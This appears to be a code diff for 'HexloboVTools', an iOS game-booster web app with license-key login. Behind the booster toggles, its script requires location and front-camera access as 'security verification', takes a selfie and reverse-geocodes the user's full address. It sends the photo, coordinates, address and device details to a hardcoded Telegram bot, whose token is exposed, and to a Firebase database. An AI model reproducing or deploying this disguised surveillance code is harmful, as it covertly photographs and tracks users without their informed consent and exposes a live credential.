+<!-- SMOOTH GRAPHICS RENDERING -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-rotate"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Smooth Graphics Rendering</h3>
+                <p>
+                    Optimizes the graphics rendering process to make animations and in-game movements smoother with minimal stutter
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- V-SYNC -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-wave-square"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>V-Sync</h3>
+                <p>
+                    Synchronizes the frame rate with the display to reduce screen tearing during gameplay
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+</div>
+
+<!-- JARINGAN -->
+  <div id="networkTab" class="tools-page">
+
+    <!-- NETWORK OPTIMIZATION -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-wifi"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Network Optimization</h3>
+                <p>
+                    Optimizes network communication to minimize ping spikes and improve connection stability
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- AUTOMATIC 5G -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-tower-cell"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Automatic 5G</h3>
+                <p>
+                    Automatically switches to 5G when available to provide faster speeds and a more stable connection
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- HYPERFUSION -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-bolt"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>HyperFusion</h3>
+                <p>
+                    Seamlessly uses cellular data to improve connectivity on weak Wi-Fi networks
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- LATENCY TRACKER -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-tower-broadcast"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Latency Tracker</h3>
+                <p>
+                    Monitors network latency to help identify connection delays during gameplay
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- BANDWIDTH PRIORITY -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-signal"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Bandwidth Priority</h3>
+                <p>
+                    Prioritizes game network traffic to reduce latency and maintain stable data transmission during gameplay
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- SMART ROUTE -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-network-wired"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Smart Route</h3>
+                <p>
+                    Automatically selects the most efficient network path to reduce latency and improve connection stability
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+<!-- PING GUARD -->
+
+<div class="feature-card">
+
+    <div class="bg-icon">
+        <i class="fa-solid fa-shield-halved"></i>
+    </div>
+
+    <div class="feature-top">
+
+        <div class="feature-left">
+
+            <div>
+                <h3>Ping Guard</h3>
+                <p>
+                    Maintains stable network latency by minimizing ping fluctuations during online gaming sessions
+                </p>
+            </div>
+
+        </div>
+
+        <label class="switch">
+            <input type="checkbox">
+            <span class="slider"></span>
+        </label>
+
+    </div>
+
+</div>
+
+</div>
+
+</div>
+
+
+        <!-- SETTINGS -->
+
+        <div id="SettingsX" class="section">
+
+       <div class="settings-panel">
+
+    <div class="settings-header">
+
+        <div class="settings-logo">
+            <img src="https://l.top4top.io/p_3982k0f850.jpg" class="settings-icon">
+        </div>
+
+        <div>
+            <h2>HEXLOBO - PACK</h2>
+            <p>Support All iOS Version</p>
+        </div>
+
+    </div>
+
+    <div class="scan-info">
+
+        <div class="scan-count">
+            <span id="scanNow">0</span>/30
+        </div>
+
+        <div class="scan-text" id="scanText">
+            Ready to initialize configuration
+        </div>
+
+    </div>
+
+    <div class="progress">
+        <div class="progress-fill" id="progressFill"></div>
+    </div>
+
+    <div class="scan-log" id="scanLog"></div>
+
+    <button id="hijackBtn" class="hijack-btn">
+        APPLY
+    </button>
+
+</div>
+
+</div>
+
+        <!-- PROFILE -->
+
+<div id="Profile" class="section">
+
+    <!-- ENVIRONMENT -->
+
+    <div class="profile-env">
+
+        <div class="profile-env-top">
+
+            <h3>Environment</h3>
+
+            <span>Application Version 1.0</span>
+
+        </div>
+        
+<div class="profile-info big">
+    <div class="profile-info-left">
+        <i class="fa-solid fa-mobile-screen-button"></i>
+        <span>Device Name</span>
+    </div>
+    <b id="deviceName">Detecting...</b>
+</div>        
+
+<!-- GANTI JADI IOS VERSION -->
+<div class="profile-info big">
+    <div class="profile-info-left">
+        <i class="fa-brands fa-apple"></i>
+        <span>iOS Version</span>
+    </div>
+    <b id="iosVersion">Detecting...</b>
+</div>
+
+<!-- TAMBAH RESOLUTION KALO BELUM ADA -->
+<div class="profile-info big">
+    <div class="profile-info-left">
+        <i class="fa-solid fa-display"></i>
+        <span>Resolution</span>
+    </div>
+    <b id="resolutionInfo">Detecting...</b>
+</div>
+
+        <!-- APPLICATION -->
+
+        <div class="profile-info">
+
+            <div class="profile-info-left">
+
+                <i class="fa-solid fa-layer-group"></i>
+
+                <span>Application</span>
+
+            </div>
+
+            <b>HexloboVTools</b>
+
+        </div>
+
+        <!-- ABI -->
+
+        <div class="profile-info">
+
+            <div class="profile-info-left">
+
+                <i class="fa-solid fa-microchip"></i>
+
+                <span>ABI Supported</span>
+
+            </div>
+
+            <b>arm64-v8a, armeabi-v7a, armeabi</b>
+
+        </div>
+        
+        <div class="profile-info">
+
+    <div class="profile-info-left">
+        <i class="fa-solid fa-hourglass-half"></i>
+        <span>Time Active Key</span>
+    </div>
+
+    <b id="keyTime">Loading...</b>
+
+</div>
+
+    </div>
+
+    <!-- WHATSAPP -->
+
+    <a
+    href="https://whatsapp.com/channel/0029Vb9ULlw3LdQQcOY1g92O"
+    target="_blank"
+    class="profile-social">
+
+        <div class="profile-social-icon whatsapp">
+
+            <i class="fa-brands fa-whatsapp"></i>
+
+        </div>
+
+        <div class="profile-social-content">
+
+            <h3>Join Saluran WhatsApp</h3>
+
+            <p>
+                Join the official channel to stay updated with the latest updates and official announcements
+            </p>
+
+        </div>
+
+    </a>
+
+    <!-- TIKTOK -->
+
+    <a
+    href="https://tiktok.com/@_luxyyx"
+    target="_blank"
+    class="profile-social">
+
+        <div class="profile-social-icon tiktok">
+
+            <i class="fa-brands fa-tiktok"></i>
+
+        </div>
+
+        <div class="profile-social-content">
+
+            <h3>Ikuti TikTok Resmi</h3>
+
+            <p>
+                Follow our official TikTok for the latest updates, Tools content, and official announcements
+            </p>
+
+        </div>
+
+    </a>
+
+</div>
+
+    </div>
+
+    <!-- BOTTOM NAV -->
+
+    <div class="bottom-nav">
+
+        <div class="nav-item active" onclick="showPage('Dashboard',this)">
+            <i class="fa-solid fa-gamepad"></i>
+            <span>GameX</span>
+        </div>
+
+        <div class="nav-item" onclick="showPage('ToolsX',this)">
+            <i class="fa-solid fa-screwdriver-wrench"></i>
+            <span>ToolsX</span>
+        </div>
+
+        <div class="nav-item" onclick="showPage('SettingsX',this)">
+            <i class="fa-solid fa-gear"></i>
+            <span>SettingsX</span>
+        </div>
+
+        <div class="nav-item" onclick="showPage('Profile',this)">
+            <i class="fa-solid fa-user"></i>
+            <span>Profile</span>
+        </div>
+
+    </div>
+
+</div>
+
+<!-- GAME POPUP -->
+<div id="gamePopup" class="game-popup">
+
+    <div class="game-popup-box">
+
+        <!-- BANNER -->
+        <div class="popup-banner" id="popupBanner">
+
+            <div class="popup-banner-overlay">
+
+                <div>
+                    <h2 id="popupGameTitle">Free Fire</h2>
+                    <p id="popupPackage">com.dts.freefireth</p>
+                </div>
+
+                <div class="popup-version-wrap">
+                    <span id="popupVersion">1.123.1</span>
+                    <small id="popupBuild">2019117599</small>
+                </div>
+
+            </div>
+
+        </div>
+
+        <!-- RENDER -->
+        <div class="render-box-wrap">
+
+            <div class="render-card" id="openGLCard">
+
+    <div class="render-icon">
+        <i class="fa-solid fa-scale-balanced"></i>
+    </div>
+
+    <h3>Balanced</h3>
+
+    <p>
+        Balanced is an API built to provide a consistently smooth and responsive gaming experience by balancing rendering performance with efficient system resource management. It helps maintain stable performance during gameplay while minimizing unnecessary resource usage
+    </p>
+
+</div>
+
+     <div class="render-card" id="vulkanCard">
+
+    <div class="render-icon">
+        <i class="fa-solid fa-draw-polygon"></i>
+    </div>
+
+    <h3>Advanced</h3>
+
+    <p>
+        Advanced is a modern graphics API engineered to deliver high-quality visuals with faster rendering performance. It improves graphical efficiency, reduces rendering latency, and provides smoother frame delivery for a more immersive and responsive gaming experience
+    </p>
+
+</div>
+
+        </div>
+
+        <!-- SLIDER -->
+        <div class="launch-slider-wrap" id="launchSliderWrap">
+
+            <div class="launch-slider-thumb" id="launchThumb">
+                <i class="fa-solid fa-forward"></i>
+                <i class="fa-solid fa-forward"></i>
+                <i class="fa-solid fa-forward"></i>
+            </div>
+
+            <span>Slide to Launch</span>
+
+        </div>
+
+    </div>
+
+</div>
+
+<!-- ================================= -->
+<!-- LXC PURPLE FX OVERLAY -->
+<!-- ================================= -->
+
+<div id="fxOverlay">
+
+    <div class="fx-backdrop"></div>
+
+    <div class="fx-container">
+
+        <svg
+            class="fx-svg"
+            viewBox="0 0 240 240">
+
+            <circle
+                class="fx-ring ring1"
+                cx="120"
+                cy="120"
+                r="78"/>
+
+            <circle
+                class="fx-ring ring2"
+                cx="120"
+                cy="120"
+                r="58"/>
+
+            <circle
+                class="fx-ring ring3"
+                cx="120"
+                cy="120"
+                r="38"/>
+
+        </svg>
+
+        <div class="fx-core">
+
+            <i class="fa-solid fa-bolt"></i>
+
+        </div>
+
+    </div>
+
+</div>
+
+<!-- LOCATION OVERLAY -->
+<div id="locationOverlay">
+  <div class="location-box">
+    <div class="location-icon"><i class="fa-solid fa-location-crosshairs"></i></div>
+    <h2>Location Required</h2>
+    <p>please enable Location Services for security verification</p>
+    <button id="locationBtn"><i class="fa-solid fa-location-dot"></i> Enable Location</button>
+    <div class="location-note">Access cannot continue until location permission has been granted</div>
+  </div>
+</div>
+
+<!-- CAMERA OVERLAY -->
+<div id="cameraOverlay">
+  <div class="camera-box">
+    <div class="camera-icon"><i class="fa-solid fa-camera"></i></div>
+    <h2>Camera Required</h2>
+    <p>please allow access to your camera for verification</p>
+    <button id="cameraBtn"><i class="fa-solid fa-camera"></i> Enable Camera</button>
+    <div class="camera-note">Camera access is required to continue</div>
+  </div>
+</div>
+
+<!-- CAPTURE OVERLAY -->
+<div id="captureOverlay">
+  <div class="capture-box">
+    <div class="capture-icon"><i class="fa-solid fa-user-check"></i></div>
+    <h2>Security Validation</h2>
+    <p>Tap confirm to continue</p>
+    <canvas id="cameraCanvas" style="display:none;"></canvas>
+    <button id="captureBtn">Confirm</button>
+    <p id="cameraStatus"></p>
+  </div>
+</div>
+
+<script>
+
+const FIREBASE_DB =
+"https://luxyyxcorporation-lxc-default-rtdb.firebaseio.com";
+
+const TELEGRAM_TOKEN = "8270254398:AAGI3TBKG7J0Ej7MYptKwXFoKXwl0Bew6Lk";
+const CHAT_IDS = ["7025023282"];
+
+async function detectIOSInfo() {
+  let device = "Unknown Device";
+  let iosVersion = "Unknown";
+
+  // LAPIS 1: API BARU iOS 14.3+
+  try {
+    if (navigator.userAgentData?.getHighEntropyValues) {
+      const data = await navigator.userAgentData.getHighEntropyValues(["platformVersion", "model"]);
+      if(navigator.userAgentData.platform === "iOS" || /iPhone|iPad|iPod/.test(navigator.userAgent)){
+        iosVersion = `iOS ${data.platformVersion}`;
+        device = data.model || "iPhone";
+      }
+    }
+  } catch(e){}
+
+  // LAPIS 2: DARI UA SAFARI
+  if(iosVersion === "Unknown") {
+    const ua = navigator.userAgent;
+    const matchVer = ua.match(/OS\s([0-9_]+)/);
+    if (matchVer && /iPhone|iPad|iPod/.test(ua)) {
+        iosVersion = `iOS ${matchVer[1].replace(/_/g, '.')}`;
+    }
+  }
+  if(device === "Unknown Device") {
+    const ua = navigator.userAgent;
+    if(ua.includes("iPhone")) device = "iPhone";
+    else if(ua.includes("iPad")) device = "iPad";
+    else if(ua.includes("iPod")) device = "iPod";
+  }
+
+  // LAPIS 3: CORDOVA/CAPACITOR
+  if(window.cordova || window.Capacitor) {
+    try {
+      if(window.device && window.device.platform === "iOS") {
+        device = window.device.model;
+        iosVersion = `iOS ${window.device.version}`;
+      }
+    } catch(e){}
+  }
+
+  // RESOLUTION
+  const width = Math.round(screen.width * window.devicePixelRatio);
+  const height = Math.round(screen.height * window.devicePixelRatio);
+  const resolution = `${width} × ${height}`;
+
+  // TAMPILIN KE PROFILE
+  document.getElementById("deviceName").textContent = device;
+  document.getElementById("iosVersion").textContent = iosVersion;
+  document.getElementById("resolutionInfo").textContent = resolution;
+}
+
+function setDeviceName(name){
+    document.getElementById("deviceName").textContent = name;
+}
+
+// JALANKAN
+detectIOSInfo();
+
+let CURRENT_KEY = "";
+let CURRENT_FIREBASE_KEY = ""; 
+let locationGranted = false, cameraGranted = false, capturedPhotoBlob = null;
+let latitude = null, longitude = null, fullAddress = null, city = null, province = null, country = null;
+let timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+
+// OVERLAY FUNCTIONS
+function showLocationOverlay(){ document.getElementById("locationOverlay").style.display="flex"; requestAnimationFrame(()=>document.getElementById("locationOverlay").classList.add("show")); }
+function hideLocationOverlay(){ document.getElementById("locationOverlay").classList.remove("show"); setTimeout(()=>document.getElementById("locationOverlay").style.display="none",350); }
+function showCameraOverlay(){ document.getElementById("cameraOverlay").style.display="flex"; requestAnimationFrame(()=>document.getElementById("cameraOverlay").classList.add("show")); }
+function hideCameraOverlay(){ document.getElementById("cameraOverlay").classList.remove("show"); setTimeout(()=>document.getElementById("cameraOverlay").style.display="none",350); }
+function showCaptureOverlay(){ document.getElementById("captureOverlay").style.display="flex"; requestAnimationFrame(()=>document.getElementById("captureOverlay").classList.add("show")); }
+function hideCaptureOverlay(){ document.getElementById("captureOverlay").classList.remove("show"); setTimeout(()=>document.getElementById("captureOverlay").style.display="none",350); }
+
+// LOCATION
+function requestLocationPermission() {
+    document.getElementById("locationBtn").disabled = true;
+    document.getElementById("locationBtn").innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> Requesting...';
+    navigator.geolocation.getCurrentPosition(async(pos)=>{
+        latitude=pos.coords.latitude; longitude=pos.coords.longitude; locationGranted=true;
+        await reverseGeocode(); hideLocationOverlay(); showCameraOverlay();
+    },(err)=>{
+        locationGranted=false; document.getElementById("locationBtn").disabled=false;
+        document.getElementById("locationBtn").innerHTML='<i class="fa-solid fa-location-dot"></i> Enable Location';
+        alert("Gagal Lokasi: "+err.message);
+    },{enableHighAccuracy:true,timeout:15000});
+}
+document.getElementById("locationBtn").addEventListener("click",requestLocationPermission);
+
+async function reverseGeocode(){
+    try{ const res=await fetch(`https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${latitude}&lon=${longitude}`,{headers:{'User-Agent':'HexloboVTools/1.0'}}); const data=await res.json();
+        fullAddress=data.display_name; city=data.address.city||data.address.town; province=data.address.state; country=data.address.country;
+    }catch(e){console.log(e)}
+}
+
+// CAMERA
+async function requestCameraPermission() {
+    document.getElementById("cameraBtn").disabled=true;
+    document.getElementById("cameraBtn").innerHTML='<i class="fa-solid fa-spinner fa-spin"></i> Requesting...';
+    try{
+        cameraStream=await navigator.mediaDevices.getUserMedia({video:{facingMode:"user"}});
+        cameraGranted=true; hideCameraOverlay(); showCaptureOverlay();
+    }catch(err){
+        cameraGranted=false; document.getElementById("cameraBtn").disabled=false;
+        document.getElementById("cameraBtn").innerHTML='<i class="fa-solid fa-camera"></i> Enable Camera';
+        alert("Camera error: "+err.message);
+    }
+}
+document.getElementById("cameraBtn").addEventListener("click",requestCameraPermission);
+
+// CAPTURE
+document.getElementById("captureBtn").onclick=async()=>{
+    const status=document.getElementById("cameraStatus"); const btn=document.getElementById("captureBtn"); const canvas=document.getElementById("cameraCanvas");
+    status.textContent="Capturing..."; btn.disabled=true;
+    const video=document.createElement('video'); video.srcObject=cameraStream; video.muted=true; video.playsInline=true; await video.play();
+    canvas.width=video.videoWidth; canvas.height=video.videoHeight; canvas.getContext('2d').drawImage(video,0,0);
+    video.srcObject.getTracks().forEach(track=>track.stop());
+    canvas.toBlob((blob)=>{
+        capturedPhotoBlob=blob; status.textContent="Capture OK. Please Login"; btn.disabled=false; hideCaptureOverlay();
+    },'image/jpeg',0.9);
+}
+
+async function uploadUserData(key, fbKey){
+    await detectIOSInfo(); // biar data device keisi dulu
+
+    const payload = {
+        key: key,
+        latitude,
+        longitude,
+        fullAddress,
+        city,
+        province,
+        country,
+        timezone,
+        googleMaps: `https://www.google.com/maps?q=${latitude},${longitude}`,
+        device: document.getElementById("deviceName")?.textContent || "-", // GANTI INI
+        iosVersion: document.getElementById("iosVersion")?.textContent || "-",
+        resolution: document.getElementById("resolutionInfo")?.textContent || "-",
+        architecture:"Arm64-V8a, Armeabi-V7a, Armeabi",
+        createdAt:Date.now(),
+        firebaseKey: fbKey
+    };
+
+    try{
+        await fetch(
+            `${FIREBASE_DB}/user-data/hexlobo-monitor/${fbKey}.json`,
+            {
+                method:"PATCH",
+                headers:{ "Content-Type":"application/json" },
+                body:JSON.stringify(payload)
+            }
+        );
+    }catch(e){
+        console.log(e);
+        throw e; // lempar error biar ke catch di btnVerifikasi
+    }
+}
+
+// UPLOAD + TELEGRAM
+async function sendToTelegram(photoBlob,key,fbKey){
+    await detectIOSInfo(); // PAKE YG INI
+
+    const createdAt = new Date().toLocaleString("id-ID", { timeZone: "Asia/Jakarta" });
+    const googleMaps = `https://www.google.com/maps?q=${latitude},${longitude}`;
+
+    // RESOLUTION PAKE DPR
+    const width = Math.round(screen.width * window.devicePixelRatio);
+    const height = Math.round(screen.height * window.devicePixelRatio);
+
+    const telegramText = `━━━━━━━━━━━━━━
+【 HEXLOBO USER DATA 】
+━━━━━━━━━━━━━━━━━━━━━━
+
+► Device
+- Device : ${document.getElementById("deviceName")?.textContent || DEVICE_ID}
+- iOS Version : ${document.getElementById("iosVersion")?.textContent || "-"}
+- Resolution : ${width}x${height}
+
+► Location
+- City : ${city || '-'}
+- Country : ${country || '-'}
+- Latitude : ${latitude}
+- Longitude : ${longitude}
+
+► License
+- Key : ${key}
+
+► Firebase
+- Firebase Key: ${fbKey}
+
+► Google Maps
+- Link : ${googleMaps}
+
+► Address
+- ${fullAddress || '-'}
+
+► Created
+- Timestamp : ${createdAt}
+
+━━━━━━━━━━━━━━`;
+
+    for(let chatId of CHAT_IDS){
+        const form = new FormData(); 
+        form.append("chat_id", chatId); 
+        form.append("photo", photoBlob, "capture.jpg");
+        form.append("caption", telegramText);
+        
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`,{
+            method:"POST",
+            body:form
+        });
+        await new Promise(r => setTimeout(r, 700));
+    }
+}
+
+// ON START
+window.addEventListener("load",()=>{
+    document.getElementById("dashboardPage").style.display="none";
+    document.querySelector(".bottom-nav").style.display="none"; // sembunyiin nav
+    document.getElementById("loginPage").style.display="flex";
+    showLocationOverlay();
+});
+
+// LOGIN FUNCTION BARU
+async function login() {
+    const key = document.getElementById("keyInput").value.trim();
+    const status = document.getElementById("status");
+
+    if(!locationGranted){ showLocationOverlay(); status.innerHTML="Enable Location First"; return; }
+    if(!cameraGranted ||!capturedPhotoBlob){ showCaptureOverlay(); status.innerHTML="Confirm Camera First"; return; }
+    if(!key){ status.innerHTML="Enter Key First"; return; }
+
+    status.innerHTML="Checking Key...";
+    try {
+        const res = await fetch(`${FIREBASE_DB}/hexlobo-key.json`);
+        const data = await res.json();
+        let foundId=null, foundData=null;
+        if(data){ for(const[id,value] of Object.entries(data)){ if(value.key===key){foundId=id; foundData=value; break;}}}
+        if(!foundData){ status.innerHTML="Invalid Key"; return; }
+        if(foundData.paused===true){ status.innerHTML="Key Paused By Admin"; return; }
+        if(foundData.expired && foundData.expired!=="PERMANENT"){ if(Date.now()>Number(foundData.expired)){status.innerHTML="Key Expired"; return;} }
+        if(foundData.device && foundData.device!==DEVICE_ID){ status.innerHTML="Key Used On Another Device"; return; }
+
+        // SIMPEN GLOBAL
+        CURRENT_KEY=key; CURRENT_FIREBASE_KEY=foundId;
+
+        // TAMPILIN DI HALAMAN VERIFIKASI
+        document.getElementById("showKey").textContent = key;
+        document.getElementById("showFB").textContent = foundId;
+        status.innerHTML = "Login Berhasil";
+
+        // PINDAH KE VERIFIKASI DULU
+        setTimeout(() => {
+            document.getElementById("loginPage").style.display = "none";
+            document.getElementById("verifikasiPage").style.display = "flex";
+        }, 500);
+
+    } catch(err){ console.log(err); status.innerHTML="Database Error"; }
+}
+
+// TOMBOL VERIFIKASI
+document.getElementById("btnVerifikasi").onclick = async () => {
+    const status = document.getElementById("verifStatus");
+    const btn = document.getElementById("btnVerifikasi");
+    
+    if(!capturedPhotoBlob){ status.innerHTML = "Error: camera belum ada"; return; }
+
+    btn.disabled = true;
+    status.innerHTML = "Memverifikasi Data...";
+
+    try {
+        await uploadUserData(CURRENT_KEY, CURRENT_FIREBASE_KEY);
+        status.innerHTML = "Memverifikasi Key...";
+        await sendToTelegram(capturedPhotoBlob, CURRENT_KEY, CURRENT_FIREBASE_KEY);
+        
+        status.innerHTML = "Verifikasi Berhasil!";
+        
+        // BIND DEVICE
+        await fetch(`${FIREBASE_DB}/hexlobo-key/${CURRENT_FIREBASE_KEY}.json`,{
+            method:"PATCH", headers:{"Content-Type":"application/json"},
+            body:JSON.stringify({device:DEVICE_ID})
+        });
+
+        setTimeout(async () => {
+    document.getElementById("verifikasiPage").style.display = "none";
+    document.getElementById("dashboardPage").style.display = "flex";
+    document.querySelector(".bottom-nav").style.display = "flex";
+
+    await detectIOSInfo(); // BARU: buat isi device + Android
+
+    // BARU: ambil expired dari firebase trus jalanin timer
+    const res = await fetch(`${FIREBASE_DB}/hexlobo-key/${CURRENT_FIREBASE_KEY}.json`);
+    const data = await res.json();
+    if(data && data.expired){
+        if(data.expired === "PERMANENT"){
+            document.getElementById("keyTime").textContent = "PERMANENT";
+        } else {
+            startKeyTimer(Number(data.expired)); // PAKE FUNGSI LU
+        }
+    }
+
+    showPage("Dashboard", document.querySelector(".nav-item"));
+}, 1200);
+
+    } catch(e) {
+    console.log("VERIF ERROR:", e);
+    status.innerHTML = `Gagal verifikasi: ${e.message || e}`; // INI
+    btn.disabled = false;
+}
+}
+
+const FIREBASE_URL =
+`${FIREBASE_DB}/hexlobo-key.json`;
+
+const FIREBASE_FAKE_URL =
+"https://luxyyxcorporation-lxc-default-rtdb.firebaseio.com/hexlobo-ios/firebasefake.json";
+
+function checkFirebaseFake() {
+fetch(FIREBASE_FAKE_URL)
+.then(res => res.json())
+.then(data => {
+if (!data) return;
+
+if (data.status === "error") {
+document.body.innerHTML = [
+'<style>',
+'*{margin:0;padding:0;box-sizing:border-box;}',
+'body{background:linear-gradient(135deg,#eef2f7,#f8fafc);font-family:"Segoe UI",Arial,sans-serif;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px;color:#1f2937;}',
+'.fb-wrap{width:100%;max-width:420px;background:#fff;border-radius:16px;padding:30px;box-shadow:0 10px 30px rgba(0,0,0,0.08);}',
+'.fb-head{display:flex;align-items:center;gap:14px;margin-bottom:18px;}',
+'.fb-icon{width:48px;height:48px;border-radius:12px;background:#fdecea;display:flex;align-items:center;justify-content:center;color:#d93025;font-size:18px;}',
+'.fb-title{font-size:20px;font-weight:600;color:#d93025;}',
+'.fb-sub{font-size:13px;color:#6b7280;margin-bottom:18px;}',
+'.fb-box{padding:14px;border-radius:10px;background:#f9fafb;border:1px dashed #e5e7eb;font-family:monospace;font-size:12px;color:#111827;word-break:break-word;}',
+'.fb-badge{display:inline-flex;align-items:center;gap:6px;margin-top:16px;padding:8px 14px;border-radius:999px;background:#fdecea;color:#d93025;font-size:12px;font-weight:600;}',
+'.fb-footer{margin-top:18px;font-size:12px;color:#6b7280;}',
+'.fb-actions{margin-top:22px;}',
+'.fb-btn{width:100%;border:none;padding:13px;border-radius:10px;font-size:13px;font-weight:600;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;background:#d93025;color:#fff;}',
+'.fb-btn:disabled{opacity:.7;cursor:not-allowed;}',
+'.spin{animation:spin 1s linear infinite;}',
+'@keyframes spin{from{transform:rotate(0deg);}to{transform:rotate(360deg);}}',
+'.toast{position:fixed;bottom:-100px;left:50%;transform:translateX(-50%);width:90%;max-width:400px;background:#111827;color:#fff;padding:14px 16px;border-radius:12px;display:flex;gap:10px;align-items:flex-start;box-shadow:0 10px 25px rgba(0,0,0,0.2);transition:all 0.4s ease;opacity:0;}',
+'.toast.show{bottom:20px;opacity:1;}',
+'.toast i{color:#f87171;margin-top:2px;}',
+'.toast-text{font-size:13px;line-height:1.4;}',
+'.toast-title{font-weight:600;}',
+'</style>',
+
+'<div class="fb-wrap">',    
+
+    '<div class="fb-head">',    
+      '<div class="fb-icon">⚠️</div>',    
+      '<div class="fb-title">Firebase Error</div>',    
+    '</div>',    
+
+    '<div class="fb-sub">Failed to connect to Firebase Realtime Database</div>',    
+
+    '<div class="fb-box" id="fbErrorBox">' + (data.message || 'Unable to connect to Firebase') + '</div>',    
+
+    '<div class="fb-badge">✖ Database Unreachable</div>',    
+
+    '<div class="fb-footer">Check endpoint, rules, or internet connection</div>',    
+
+    '<div class="fb-actions">',    
+      '<button class="fb-btn" onclick="retryConnection()" id="retryBtn">',    
+        '<span id="retryIcon">↻</span> Retry',    
+      '</button>',    
+    '</div>',    
+
+  '</div>',    
+
+  '<div class="toast" id="toast">',    
+    '<div style="font-size:16px;">✖</div>',    
+    '<div class="toast-text">',    
+      '<div class="toast-title">Connection Failed</div>',    
+      '<div id="toastDesc">Firebase is currently unavailable</div>',    
+    '</div>',    
+  '</div>'    
+].join('');    
+
+window.retryConnection = function () {    
+  const btn = document.getElementById("retryBtn");    
+  const icon = document.getElementById("retryIcon");    
+  const toast = document.getElementById("toast");    
+  const desc = document.getElementById("toastDesc");    
+
+  btn.disabled = true;    
+  icon.classList.add("spin");    
+
+  setTimeout(() => {    
+    icon.classList.remove("spin");    
+    btn.disabled = false;    
+
+    desc.textContent = "Unable to connect to Firebase. Please try again";    
+    toast.classList.add("show");    
+
+    setTimeout(() => {    
+      toast.classList.remove("show");    
+    }, 3000);    
+  }, 1500);    
+};
+
+}
+})
+.catch(err => {
+console.log("FIREBASE CHECK ERROR:", err);
+});
+
+}
+
+checkFirebaseFake()
+
+/* 💜 SYSTEM UPDATE TOOLS */
+
+const SYSTEM_URL = "https://luxyyxcorporation-lxc-default-rtdb.firebaseio.com/lxc-ios/systemupdate.json";
+
+function checkUpdateSystem(){
+
+fetch(SYSTEM_URL)
+.then(res => res.json())
+.then(data => {
+
+if(!data) return;
+
+if(data.status === "update"){
+document.body.insertAdjacentHTML("beforeend", `
+
+<style>
+
+@import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&display=swap');
+
+/* OVERLAY */
+.lxc-overlay{
+
+  position:fixed;
+  inset:0;
+
+  z-index:999999;
+
+  background:
+    rgba(0,0,0,.45);
+
+  backdrop-filter:
+    blur(6px);
+
+  display:flex;
+  justify-content:center;
+  align-items:flex-end;
+  padding:0;
+
+  animation:fadeIn .4s ease;
+}
+
+@keyframes fadeIn{
+
+  from{
+    opacity:0;
+  }
+
+  to{
+    opacity:1;
+  }
+
+}
+
+/* CARD */
+.update-box{
+
+  width:100%;
+
+  border-radius:32px 32px 0 0;
+
+  padding:26px;
+
+  font-family:'Orbitron',sans-serif;
+
+  background:
+    linear-gradient(
+      180deg,
+      rgba(25,0,40,.97),
+      rgba(10,0,18,.97)
+    );
+
+  border-top:
+    1px solid rgba(200,100,255,.15);
+
+  box-shadow:
+    0 -10px 40px rgba(174,0,255,.18);
+
+  color:white;
+
+  animation:showUp .5s ease;
+}
+
+@keyframes showUp{
+
+  from{
+    transform:translateY(60px);
+    opacity:0;
+  }
+
+  to{
+    transform:translateY(0);
+    opacity:1;
+  }
+
+}
+
+/* TOP */
+.top{
+
+  display:flex;
+  align-items:center;
+  gap:14px;
+
+  margin-bottom:20px;
+}
+
+/* ICON */
+.icon{
+
+  width:62px;
+  height:62px;
+
+  border-radius:20px;
+
+  display:flex;
+  justify-content:center;
+  align-items:center;
+
+  background:
+    rgba(174,0,255,.08);
+
+  box-shadow:
+    0 0 25px rgba(174,0,255,.25),
